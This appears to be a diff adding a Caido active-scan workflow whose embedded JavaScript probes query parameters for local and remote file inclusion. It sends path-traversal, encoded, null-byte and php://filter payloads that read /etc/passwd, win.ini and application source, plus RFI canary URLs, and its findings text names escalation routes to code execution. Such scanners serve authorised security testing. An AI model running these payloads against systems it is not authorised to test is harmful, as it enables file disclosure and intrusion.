@@ -1,0 +1,91 @@
+{
+  "description": "Tests file-ish parameters for LFI (read local files via traversal + PHP wrappers) and RFI (include a remote URL). Covers AppSecExplained \"File Inclusion\" and OWASP Path Traversal. Signatures: /etc/passwd (root:x:), win.ini ([fonts]), base64 php://filter output, and RFI canary reflection.",
+  "edition": 2,
+  "graph": {
+    "edges": [
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 0
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 2
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 2
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      }
+    ],
+    "nodes": [
+      {
+        "alias": "active_start",
+        "definition_id": "caido/active-start",
+        "display": {
+          "x": 80,
+          "y": 40
+        },
+        "id": 0,
+        "inputs": [],
+        "name": "Active Start",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "active_end",
+        "definition_id": "caido/active-end",
+        "display": {
+          "x": 80,
+          "y": 340
+        },
+        "id": 1,
+        "inputs": [],
+        "name": "Active End",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "javascript",
+        "definition_id": "caido/http-code-js",
+        "display": {
+          "x": 80,
+          "y": 180
+        },
+        "id": 2,
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$active_start.request",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "response",
+            "value": {
+              "data": "$active_start.response",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "code",
+            "value": {
+              "data": "/**\n * ============================================================================\n *  ACTIVE WORKFLOW \u2014 Local/Remote File Inclusion (LFI / RFI) Prober\n * ============================================================================\n *  WHAT IT DOES\n *    Tests file-ish parameters for LFI (read local files via traversal + PHP\n *    wrappers) and RFI (include a remote URL). Covers AppSecExplained \"File\n *    Inclusion\" and OWASP Path Traversal. Signatures: /etc/passwd (root:x:),\n *    win.ini ([fonts]), base64 php://filter output, and RFI canary reflection.\n *\n *  VARIANTS TRIED\n *    ../ traversal (deep), null-byte, double-encode, php://filter (base64 source\n *    disclosure), data:// and expect:// wrappers, and an RFI canary host.\n *\n *  HOW TO RUN  (ACTIVE \u2014 right-click a request with a filename/page param)\n *  \u26a0 Authorised targets only. RFI uses a benign non-resolving canary.\n * ============================================================================\n */\nexport async function run({ request }, sdk) {\n  if (!request) { sdk.console.log(\"no request\"); return; }\n  const rid = Math.random().toString(36).slice(2, 8);\n  const bodyStr = (b) => { try { if (b && b.toText) return b.toText(); if (b && b.toRaw) return sdk.asString(b.toRaw()); return b ? sdk.asString(b) : \"\"; } catch (e) { return \"\"; } };\n  const payloads = [\n    \"../../../../../../../../etc/passwd\",\n    \"....//....//....//....//....//etc/passwd\",\n    \"..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd\",\n    \"%252e%252e%252fetc%252fpasswd\",\n    \"../../../../../../../../etc/passwd%00\",\n    \"..\\\\..\\\\..\\\\..\\\\..\\\\..\\\\windows\\\\win.ini\",\n    \"php://filter/convert.base64-encode/resource=index.php\",\n    `http://lfi-canary-${rid}.example.com/x.txt`,   // RFI\n    `\\\\\\\\lfi-canary-${rid}.example.com\\\\x`,          // UNC RFI (windows)\n  ];\n  const params = (request.getQuery() || \"\").split(\"&\").filter(Boolean).map((p) => p.split(\"=\")[0]);\n  if (!params.length) { sdk.console.log(\"LFI/RFI: no query params (try the path or a POST body param manually).\"); return; }\n  const send = async (name, pl) => {\n    const spec = request.toSpec();\n    const parts = (request.getQuery() || \"\").split(\"&\").filter(Boolean).filter((p) => p.split(\"=\")[0] !== name);\n    parts.push(name + \"=\" + encodeURIComponent(pl));\n    try { spec.setQuery(parts.join(\"&\")); } catch (e) {}\n    return sdk.requests.send(spec);\n  };\n  let hit = false;\n  for (const name of params) for (const pl of payloads) {\n    let res; try { res = await send(name, pl); } catch (e) { continue; }\n    const body = bodyStr(res.response.getBody());\n    if (!body) continue;\n    let sig = null;\n    if (/root:.*:0:0:/.test(body)) sig = \"/etc/passwd contents (LFI)\";\n    else if (/\\[fonts\\]/i.test(body) && /win\\.ini/i.test(pl)) sig = \"win.ini contents (LFI)\";\n    else if (pl.indexOf(\"php://filter\") !== -1 && /^[A-Za-z0-9+/=\\s]{80,}$/.test(body.trim().slice(0, 200))) sig = \"base64 source via php://filter (LFI source disclosure)\";\n    if (sig) {\n      hit = true;\n      sdk.console.log(`[LFI] \"${name}\" -> ${sig}: ${pl}`);\n      await sdk.findings.create({ title: `File Inclusion (LFI) \u2014 \"${name}\"`, description: `Parameter \"${name}\" on ${request.getMethod()} ${request.getPath()} (${request.getHost()}) returned ${sig} for:\\n  ${pl}\\nEscalate: read source/config, log-poisoning to RCE, php://filter chains, /proc/self/environ. Fix: never pass user input to file APIs; allow-list + canonicalize. See the File-Inclusion explainer + payloads/lfi-traversal/.`, reporter: \"Active: LFI/RFI Prober\", request: res.request });\n      break;\n    }\n  }\n  if (!hit) sdk.console.log(\"LFI/RFI: no file content disclosed. For RFI/blind LFI use an OOB collector and watch for the canary host.\");\n}\n",
+              "kind": "string"
+            }
+          }
+        ],
+        "name": "Javascript",
+        "version": "0.1.0"
+      }
+    ]
+  },
+  "id": "2225fd4d-842f-4d01-b888-6db5830b2c5c",
+  "kind": "active",
+  "name": "Local/Remote File Inclusion (LFI / RFI) Prober"
+}
